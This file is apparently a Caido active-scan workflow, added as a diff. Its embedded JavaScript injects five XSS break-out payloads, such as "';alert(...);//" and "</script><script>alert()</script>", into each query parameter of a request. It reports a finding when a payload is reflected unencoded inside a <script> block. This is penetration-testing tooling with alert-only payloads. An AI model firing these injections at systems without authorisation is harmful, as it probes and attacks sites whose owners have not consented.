@@ -1,0 +1,91 @@
+{
+  "description": "Tests reflection that lands INSIDE a <script> block or an inline JS string (var x = \"REFLECTED\"). Injects string break-outs and </script> break-outs and reports which executes.",
+  "edition": 2,
+  "graph": {
+    "edges": [
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 0
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 2
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 2
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 1
+        }
+      }
+    ],
+    "nodes": [
+      {
+        "alias": "active_start",
+        "definition_id": "caido/active-start",
+        "display": {
+          "x": 80,
+          "y": 40
+        },
+        "id": 0,
+        "inputs": [],
+        "name": "Active Start",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "active_end",
+        "definition_id": "caido/active-end",
+        "display": {
+          "x": 80,
+          "y": 340
+        },
+        "id": 1,
+        "inputs": [],
+        "name": "Active End",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "javascript",
+        "definition_id": "caido/http-code-js",
+        "display": {
+          "x": 80,
+          "y": 180
+        },
+        "id": 2,
+        "inputs": [
+          {
+            "alias": "request",
+            "value": {
+              "data": "$active_start.request",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "response",
+            "value": {
+              "data": "$active_start.response",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "code",
+            "value": {
+              "data": "/**\n * ============================================================================\n *  ACTIVE WORKFLOW \u2014 XSS Variant: JavaScript / <script> Context\n * ============================================================================\n *  WHAT IT DOES\n *    Tests reflection that lands INSIDE a <script> block or an inline JS string\n *    (var x = \"REFLECTED\"). Injects string break-outs and </script> break-outs\n *    and reports which executes.\n *\n *  VARIANT FOCUS: JS string break  ( ';alert()//  \"-alert()-\"  </script> )\n *\n *  HOW TO RUN  (ACTIVE \u2014 right-click a request)\n * ============================================================================\n */\nexport async function run({ request }, sdk) {\n  if (!request) { sdk.console.log(\"no request\"); return; }\n  const rid = Math.random().toString(36).slice(2, 8);\n  const mark = \"js\" + rid;\n  const payloads = [\n    `${mark}';alert(${rid});//`,\n    `${mark}\";alert(${rid});//`,\n    `${mark}'-alert(${rid})-'`,\n    `${mark}\\\\';alert(${rid});//`,\n    `${mark}</script><script>alert(${rid})</script>`,\n  ];\n  const bodyStr = (b) => { try { if (b && b.toText) return b.toText(); if (b && b.toRaw) return sdk.asString(b.toRaw()); return b ? sdk.asString(b) : \"\"; } catch (e) { return \"\"; } };\n  const params = (request.getQuery() || \"\").split(\"&\").filter(Boolean).map((p) => p.split(\"=\")[0]);\n  if (!params.length) { sdk.console.log(\"Script XSS: no query params.\"); return; }\n  const send = async (name, pl) => {\n    const spec = request.toSpec();\n    const parts = (request.getQuery() || \"\").split(\"&\").filter(Boolean);\n    let done = false;\n    const q = parts.map((p) => { const n = p.split(\"=\")[0]; if (n === name) { done = true; return n + \"=\" + encodeURIComponent(pl); } return p; });\n    if (!done) q.push(name + \"=\" + encodeURIComponent(pl));\n    try { spec.setQuery(q.join(\"&\")); } catch (e) { try { spec.setPath(request.getPath() + \"?\" + q.join(\"&\")); } catch (e2) {} }\n    return sdk.requests.send(spec);\n  };\n  let hit = false;\n  for (const name of params) for (const pl of payloads) {\n    let res; try { res = await send(name, pl); } catch (e) { continue; }\n    const body = bodyStr(res.response.getBody());\n    if (!body) continue;\n    const i = body.indexOf(pl);\n    if (i === -1) continue;\n    // Only meaningful if the reflection is within a <script> region.\n    const before = body.slice(0, i);\n    const inScript = /<script[^>]*>(?:(?!<\\/script>)[\\s\\S])*$/i.test(before);\n    if (inScript) {\n      hit = true;\n      sdk.console.log(`[XSS/script] param \"${name}\" breaks JS string: ${pl}`);\n      await sdk.findings.create({ title: `XSS (script context) \u2014 \"${name}\"`, description: `Parameter \"${name}\" on ${request.getMethod()} ${request.getPath()} (${request.getHost()}) reflects un-encoded inside a <script> block:\\n  ${pl}\\nLikely JS execution. Fix: never place untrusted data in a JS context; JSON-encode + CSP. See payloads/xss/.`, reporter: \"Active: XSS Script Context\", request: res.request });\n      break;\n    }\n  }\n  if (!hit) sdk.console.log(\"Script XSS: no <script>-context break found.\");\n}\n",
+              "kind": "string"
+            }
+          }
+        ],
+        "name": "Javascript",
+        "version": "0.1.0"
+      }
+    ]
+  },
+  "id": "65bbb825-01e2-48b8-9930-9a1a9fb8c2e7",
+  "kind": "active",
+  "name": "XSS Variant: JavaScript / <script> Context"
+}
